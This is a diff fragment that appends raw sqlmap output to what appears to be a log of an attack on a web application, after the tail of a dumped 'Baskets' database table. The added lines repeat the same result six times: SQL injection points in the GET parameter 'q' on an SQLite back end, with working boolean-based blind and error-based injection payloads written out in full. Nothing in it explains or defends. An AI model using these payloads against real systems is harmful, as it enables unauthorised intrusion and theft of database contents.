@@ -516,3 +516,75 @@ Table: Baskets
 | 5  | 16     | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
 +----+--------+--------+--------------------------------+--------------------------------+
 
+sqlmap identified the following injection point(s) with a total of 171 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 4730=4730 AND 'eDQW%'='eDQW
+
+    Type: error-based
+    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)
+    Payload: q=test%' AND 6969=JSON_EXTRACT(CHAR(123,125),CHAR(113,118,106,112,113)||(SELECT (CASE WHEN (6969=6969) THEN 1 ELSE 0 END))||CHAR(113,106,118,107,113)) AND 'NrOJ%'='NrOJ
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 4730=4730 AND 'eDQW%'='eDQW
+
+    Type: error-based
+    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)
+    Payload: q=test%' AND 6969=JSON_EXTRACT(CHAR(123,125),CHAR(113,118,106,112,113)||(SELECT (CASE WHEN (6969=6969) THEN 1 ELSE 0 END))||CHAR(113,106,118,107,113)) AND 'NrOJ%'='NrOJ
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 4730=4730 AND 'eDQW%'='eDQW
+
+    Type: error-based
+    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)
+    Payload: q=test%' AND 6969=JSON_EXTRACT(CHAR(123,125),CHAR(113,118,106,112,113)||(SELECT (CASE WHEN (6969=6969) THEN 1 ELSE 0 END))||CHAR(113,106,118,107,113)) AND 'NrOJ%'='NrOJ
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 4730=4730 AND 'eDQW%'='eDQW
+
+    Type: error-based
+    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)
+    Payload: q=test%' AND 6969=JSON_EXTRACT(CHAR(123,125),CHAR(113,118,106,112,113)||(SELECT (CASE WHEN (6969=6969) THEN 1 ELSE 0 END))||CHAR(113,106,118,107,113)) AND 'NrOJ%'='NrOJ
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 4730=4730 AND 'eDQW%'='eDQW
+
+    Type: error-based
+    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)
+    Payload: q=test%' AND 6969=JSON_EXTRACT(CHAR(123,125),CHAR(113,118,106,112,113)||(SELECT (CASE WHEN (6969=6969) THEN 1 ELSE 0 END))||CHAR(113,106,118,107,113)) AND 'NrOJ%'='NrOJ
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 4730=4730 AND 'eDQW%'='eDQW
+
+    Type: error-based
+    Title: SQLite >= 3.9 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON path)
+    Payload: q=test%' AND 6969=JSON_EXTRACT(CHAR(123,125),CHAR(113,118,106,112,113)||(SELECT (CASE WHEN (6969=6969) THEN 1 ELSE 0 END))||CHAR(113,106,118,107,113)) AND 'NrOJ%'='NrOJ
+---
+back-end DBMS: SQLite
